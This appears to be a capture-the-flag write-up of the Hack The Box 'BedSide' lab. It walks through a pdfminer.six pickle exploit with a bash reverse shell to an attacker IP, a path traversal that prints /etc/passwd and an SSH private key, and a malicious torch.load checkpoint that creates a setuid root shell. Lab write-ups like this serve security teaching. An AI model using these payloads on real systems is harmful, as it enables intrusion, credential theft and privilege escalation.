@@ -1,0 +1,427 @@
+export const frontmatter = {
+  title: "Hack The Box BedSide Machine Writeup",
+  slug: "hack-the-box-bedside-machine-writeup",
+  category: "HTB Machine",
+  tags: "pdfminer.six, CVE-2025-64512, Path Traversal, PyTorch, Insecure Deserialization",
+  description:
+    "Complete walkthrough of the Hack The Box BedSide machine, covering pdfminer.six arbitrary code execution (CVE-2025-64512), Docker container enumeration, path traversal to SSH key extraction, and root privilege escalation through insecure PyTorch checkpoint deserialization.",
+  date: "2026-12-07",
+};
+
+export const metadata = {
+  title:
+    "HackTheBox BedSide Writeup | pdfminer.six RCE to Root via PyTorch Deserialization | loxcalhost",
+  description:
+    "Step-by-step Hack The Box BedSide walkthrough demonstrating exploitation of CVE-2025-64512 in pdfminer.six, Docker container enumeration, path traversal for SSH private key extraction, lateral movement to developer, and privilege escalation to root through insecure torch.load() checkpoint deserialization.",
+};
+
+# HackTheBox: BedSide — Writeup
+
+- **Target IP:** `10.129.1.165`
+- **Platform:** Linux
+- **Difficulty:** Medium
+
+## Reconnaissance
+
+I started with `rustscan`, a fast modern port scanner, to identify open ports on the target.
+
+`rustscan` found two open TCP ports: SSH (22) and HTTP (80).
+
+```bash
+$ rustscan -a 10.129.1.165
+
+Open 10.129.197.238:22
+Open 10.129.197.238:80
+
+PORT   STATE SERVICE REASON
+22/tcp open  ssh     syn-ack
+80/tcp open  http    syn-ack
+
+Read data files from: /usr/bin/../share/nmap
+Nmap done: 1 IP address (1 host up) scanned in 1.44 s
+```
+
+Visiting `10.129.1.165` redirected to `bedside.htb`, so I added the host to my `/etc/hosts` file:
+
+```text
+10.129.1.165 bedside.htb
+```
+
+Browsing `bedside.htb` revealed nothing that hinted at an attack vector, and directory fuzzing turned up nothing useful either. At this point I suspected the site was a static page, so I tested whether it was served as HTML or PHP. Requesting `bedside.htb/index.html` returned **Not Found**, while `bedside.htb/index.php` returned a valid page — confirming a static PHP site.
+
+Next, I fuzzed for virtual hosts:
+
+```bash
+$ ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://bedside.htb -H 'HOST: FUZZ.bedside.htb' -fc 301
+
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://bedside.htb
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+ :: Header           : Host: FUZZ.bedside.htb
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response status: 301
+________________________________________________
+
+research                [Status: 200, Size: 3152, Words: 313, Lines: 80, Duration: 348ms]
+:: Progress: [5000/5000] :: Job [1/1] :: 99 req/sec :: Duration: [0:00:53] :: Errors: 0 :
+```
+
+This uncovered a `research` subdomain, which I added to my `/etc/hosts` file:
+
+```text
+10.129.1.165 bedside.htb research.bedside.htb
+```
+
+## Initial Foothold — pdfminer.six Deserialization (CVE-2025-64512)
+
+`research.bedside.htb` hosted a file upload feature accepting `jpeg`, `jpg`, `png`, `bmp`, `tiff`, `dcm`, and `pdf` files, as well as archives.
+
+I first tested for a straightforward file upload vulnerability that might allow uploading a PHP web shell. During trial and error I triggered a useful error message that would later prove valuable:
+
+```
+MIME type mismatch. Unable to upload file to destination /var/www/research.bedside.htb/uploads
+```
+
+This error disclosed the absolute path of the upload directory on the server — a detail I would need later.
+
+Reviewing the page source revealed nothing about the underlying server stack, so I checked the HTTP response headers instead and found a telling detail:
+
+```http
+HTTP/1.1 200 OK
+Date: Thu, 23 Jul 2026 10:09:31 GMT
+Server: Apache/2.4.68 (Debian)
+X-Powered-By: pdfminer.six
+Content-Type: text/html; charset=UTF-8
+```
+
+According to the `pdfminer.six` GitHub page:
+
+> Pdfminer.six is a community maintained fork of the original PDFMiner. It is a tool for extracting information from PDF documents. It focuses on getting and analyzing text data. Pdfminer.six extracts the text from a page directly from the source code of the PDF. It can also be used to get the exact location, font, or color of the text.
+
+`pdfminer.six` has a single known vulnerability, illustrated below:
+
+![cvedetails](https://res.cloudinary.com/dbe72hpba/image/upload/photo_2026-07-24_13-38-40_xflymr.jpg)
+
+According to the advisory:
+
+> pdfminer.six will execute arbitrary code from a malicious pickle file if provided with a malicious PDF file. The `CMapDB._load_data()` function in pdfminer.six uses `pickle.loads()` to deserialize pickle files. These pickle files are supposed to be part of the pdfminer.six distribution stored in the `cmap/` directory, but a malicious PDF can specify an alternative directory and filename as long as the filename ends in `.pickle.gz`. A malicious, zipped pickle file can then contain code that executes automatically when the PDF is processed.
+
+I located a public proof of concept: [CVE-2025-64512-Polyglot-PoC](https://github.com/luigigubello/CVE-2025-64512-Polyglot-PoC).
+
+```bash
+$ git clone https://github.com/luigigubello/CVE-2025-64512-Polyglot-PoC
+$ cd CVE-2025-64512-Polyglot-PoC
+```
+
+The PoC script accepts the following arguments:
+
+- `-o` — output file
+- `-p` — target path
+- `-c` — command to execute
+
+For the exploit to work, I needed the malicious pickle file's absolute path on the target system — which I already had, courtesy of the MIME-type error message encountered earlier. With that, I generated a malicious pickle file:
+
+```bash
+$ python3 CVE-2025-64512.py -o payload.pickle.gz -p "#2Fvar#2Fwww#2Fresearch.bedside.htb#2Fuploads#2Fpayload" -c "bash -c 'bash -i >& /dev/tcp/10.10.14.124/9001 0>&1'"
+```
+
+I then copied `payload.pickle.gz` to `payload.pdf` and removed the first three lines from `payload.pdf`.
+
+Next, I started a listener:
+
+```bash
+$ nc -lvnp 9001
+```
+
+...and uploaded both files:
+
+```bash
+curl -s -F "uploadFile=@payload.pickle.gz" http://research.bedside.htb | grep -i message
+curl -s -F "uploadFile=@payload.pdf" http://research.bedside.htb | grep -i message
+```
+
+Both files were required: `payload.pickle.gz` is the actual payload — a gzip-compressed pickle blob that, once unpickled, executes the supplied command — and it must already exist at the path the PDF will reference. `payload.pdf` is the trigger; it contains no shellcode itself, only a crafted internal reference (an encoding/CMap name built from path-traversal segments) that resolves to `.../uploads/payload.pickle.gz` once pdfminer appends `.pickle.gz` to it.
+
+This granted a shell as `datawrangler`. I stabilized the reverse shell:
+
+```bash
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+CTRL+Z
+stty raw -echo; fg
+export TERM=xterm
+```
+
+## Enumeration as datawrangler
+
+Checking user information:
+
+```
+datawrangler@data-wrangler:/app$ id
+
+uid=988(datawrangler) gid=1001(dataops) groups=1001(dataops)
+```
+
+The presence of `/.dockerenv` strongly suggested I was inside a Docker container:
+
+```
+datawrangler@data-wrangler:~$ ls -la /.dockerenv
+
+-rwxr-xr-x 1 root root 0 Nov 11  2025 /.dockerenv
+```
+
+Since the current user belonged to the `dataops` group, and other users might share that group with access to files not visible under a per-user search, I searched for files by group ownership instead:
+
+```
+datawrangler@data-wrangler:/app$ find / -group dataops 2>/dev/null | grep -v "proc"
+
+/home/datawrangler/.profile
+/home/datawrangler/.bash_logout
+/home/datawrangler/.bashrc
+/home/datawrangler/.bash_history
+/tmp/portscan.sh
+/datastore
+/datastore/logs
+/datastore/raw
+/datastore/staging
+/datastore/staging/66ccee2f-0917-4514-8aba-de7baca58242.txt
+/datastore/staging/6ac1eeed-d004-4115-a034-2b4f7c51d13e.txt
+/datastore/staging/c34a18c8-34a3-48a8-8085-f99672d9b69d.txt
+/datastore/staging/2c276ac5-4ac3-44be-8a48-b50d37b5d5b2.txt
+/datastore/staging/2d7af11b-2f91-4ce4-954d-2c2bd52c05e9.txt
+/datastore/staging/b461dffb-32b5-4793-8879-255538a9a561.txt
+/datastore/staging/3376470a-944b-4584-b984-f997e34cc036.txt
+/datastore/staging/09b7f6c1-0825-4f7d-9573-0129e0f96aaf.txt
+/datastore/checkpoints
+/datastore/models
+```
+
+Nothing of immediate value was in `/datastore`, but `/tmp/portscan.sh` stood out — a simple port scanner covering ports 1–5000.
+
+I made it executable and ran it against localhost:
+
+```
+datawrangler@data-wrangler:~$ chmod +x /tmp/portscan.sh
+datawrangler@data-wrangler:~$ /tmp/portscan.sh localhost
+
+22
+80
+3000
+```
+
+Port 3000 had not appeared in the earlier external scans because the service was bound only to `127.0.0.1` inside the container rather than to a host-facing interface — explaining why neither `rustscan` nor a full external `nmap` scan surfaced it.
+
+Inspecting the service revealed a "Bedside Clinic - Image Viewer" application:
+
+```
+datawrangler@data-wrangler:~$ curl -s http://localhost:3000/ | head
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Bedside Clinic - Image Viewer</title>
+  <style>
+    body {
+      font-family: 'Segoe UI', sans-serif;
+      background-color: #f4f9fc;
+      color: #0b3d91;
+```
+
+## Lateral Movement — Path Traversal on Port 3000
+
+Inspecting the application's code revealed that the HTTP server was vulnerable to path traversal, allowing arbitrary file reads:
+
+```
+datawrangler@data-wrangler:~$ curl -s --path-as-is "http://127.0.0.1:3000/../../../../../etc/passwd"
+
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+_apt:x:42:65534::/nonexistent:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin
+systemd-timesync:x:991:991:systemd Time Synchronization:/:/usr/sbin/nologin
+messagebus:x:990:990:System Message Bus:/nonexistent:/usr/sbin/nologin
+sshd:x:989:65534:sshd user:/run/sshd:/usr/sbin/nologin
+developer:x:1000:1000:developer,,,:/home/developer:/bin/bash
+datawrangler:x:988:1001::/home/datawrangler:/bin/sh
+_laurel:x:987:987::/var/log/laurel:/bin/false
+polkitd:x:986:986:User for polkitd:/:/usr/sbin/nologin
+```
+
+Reviewing `/etc/passwd`, only `root` and `developer` had an interactive login shell (`/bin/bash`); every other account was a service account.
+
+On the assumption that `developer` might have an SSH private key, I attempted to read it directly:
+
+```
+datawrangler@data-wrangler:~$ curl -s --path-as-is "http://127.0.0.1:3000/../../../../../home/developer/.ssh/id_rsa"
+
+-----BEGIN OPENSSH PRIVATE KEY-----
+b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW
+QyNTUxOQAAACAif7DtVQ9X236vlEhd0VzSJ0ZJVzyrwAb7zT5IOZotAAAAAJj05ixK9OYs
+SgAAAAtzc2gtZWQyNTUxOQAAACAif7DtVQ9X236vlEhd0VzSJ0ZJVzyrwAb7zT5IOZotAA
+AAAEBySF+9afvOfxLBTbYWcyNm7zOrsXrKdvfkg/vvFZaiwiJ/sO1VD1fbfq+USF3RXNIn
+RklXPKvABvvNPkg5mi0AAAAAEWRldmVsb3BlckBiZWRzaWRlAQIDBA==
+-----END OPENSSH PRIVATE KEY-----
+```
+
+This worked. I saved the key locally and connected via SSH as `developer`:
+
+```
+$ ssh -i key developer@bedside.htb
+
+developer@bedside:~$ id
+uid=1000(developer) gid=1000(developer) groups=1000(developer),100(users)
+```
+
+I checked for files owned by the `users` group but found nothing of interest.
+
+## Privilege Escalation — Insecure Deserialization via torch.load
+
+Following standard privilege escalation enumeration, I checked for any commands `developer` could run via `sudo`:
+
+```
+developer@bedside:~$ sudo -l
+
+Matching Defaults entries for developer on bedside:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin, use_pty
+
+User developer may run the following commands on bedside:
+    (ALL) NOPASSWD: /usr/bin/python3 /opt/trainer/bedside_trainer.py
+```
+
+`/opt/trainer/bedside_trainer.py` was owned by root:
+
+```
+developer@bedside:~$ ls -l /opt/trainer/bedside_trainer.py
+
+-rw-rw-r-- 1 root root 10151 Jun  5 11:11 /opt/trainer/bedside_trainer.py
+```
+
+Inspecting the script revealed insecure deserialization via `torch.load` / `CheckpointLoader`, leading to arbitrary code execution.
+
+MONAI's `CheckpointLoader` internally calls `torch.load()` on whichever `.pt` file has the newest modification time in `CHECKPOINT_DIR`. Since `torch.load` uses Python's `pickle` format by default, and unpickling is Turing-complete, a maliciously crafted `.pt` file can execute arbitrary code the moment it is loaded — no explicit "run" step required. Two conditions made this exploitable:
+
+- `CHECKPOINT_DIR` is a directory the application itself writes to and is writable by the `dataops` group.
+- Checkpoint selection is based purely on file modification time (`find_latest_checkpoint`), not any signature or hash.
+
+This means anyone able to drop a file into that directory — whether through misconfigured permissions, a shared mount, a compromised upload path, or an insider — can achieve code execution the next time training resumes.
+
+`datawrangler` (my container user) owns `/datastore` and had write access to the required directories:
+
+```
+datawrangler@data-wrangler:/tmp$ ls -l /datastore/
+
+total 44
+drwxrwx--- 2 datawrangler dataops  4096 Jul 13 13:00 checkpoints
+drwxrwx--- 2 datawrangler dataops  4096 Jul 15 23:38 logs
+drwxrwx--- 2 datawrangler dataops  4096 Jul 13 13:00 models
+drwxrwx--- 2 datawrangler dataops  4096 Jul 13 13:00 processed
+drwxrwx--- 2 datawrangler dataops  4096 Jul 13 13:00 raw
+drwxrwx--- 2 datawrangler dataops 20480 Jul 23 11:13 staging
+```
+
+The code also required at least one file with an allowed extension present in either `processed/` or `staging/` before the training routine would do anything — otherwise it would log a warning and exit.
+
+I saved the following exploit script to `/tmp` via the SSH session:
+
+```python
+import torch, os
+class Evil:
+    def __reduce__(self):
+        return (os.system, ("cp /bin/bash /var/tmp/rootbash && chmod 4755 /var/tmp/rootbash",))
+torch.save({"model": Evil()}, "/tmp/checkpoint_epoch_999.pt")
+```
+
+I deliberately avoided copying `/bin/bash` into `/tmp`, since `/tmp` has the `nosuid` mount option set:
+
+```
+developer@bedside:~$ findmnt -T /tmp
+
+TARGET SOURCE FSTYPE OPTIONS
+/tmp   tmpfs  tmpfs  rw,nosuid,nodev,nr_inodes=1048576,inode64
+```
+
+With `nosuid` set on `/tmp`, even a binary created with the setuid bit would silently lose that bit on execution — the privilege escalation would appear to work but would not actually grant root.
+
+I chose `/var/tmp` instead, since it does not have `nosuid` set:
+
+```
+developer@bedside:/tmp$ findmnt -T /var/tmp
+
+TARGET SOURCE    FSTYPE OPTIONS
+/      /dev/sda4 ext4   rw,relatime,errors=remount-ro
+```
+
+I ran the exploit script:
+
+```
+developer@bedside:~$ python3 /tmp/exploit.py
+```
+
+Then, from the SSH session, I started a Python HTTP server in `/tmp`:
+
+```bash
+python3 -m http.server 9001
+```
+
+From inside the container, I downloaded the malicious checkpoint:
+
+```bash
+curl http://127.0.0.1:9001/checkpoint_epoch_999.pt -o /datastore/checkpoints/checkpoint_epoch_999.pt
+```
+
+Since `curl` preserves the original file timestamp, the checkpoint might not be recognized as the newest file, so I updated its modification time:
+
+```bash
+touch /datastore/checkpoints/checkpoint_epoch_999.pt
+```
+
+I removed the existing stray files from `/datastore/processed`, since `prepare_dataloader_from_processed` requires a valid image and the leftover `.txt` files would break the data-loading transforms before the checkpoint was ever reached:
+
+```
+datawrangler@data-wrangler:~$ rm -f /datastore/processed/*.txt
+```
+
+I then placed a valid image file in `/datastore/processed/`.
+
+From the SSH session, I triggered the training script as root:
+
+```bash
+sudo /usr/bin/python3 /opt/trainer/bedside_trainer.py
+```
+
+This executed the malicious checkpoint, creating a setuid root shell:
+
+```bash
+/var/tmp/rootbash -p
+```
+
+Giving root access on the host.
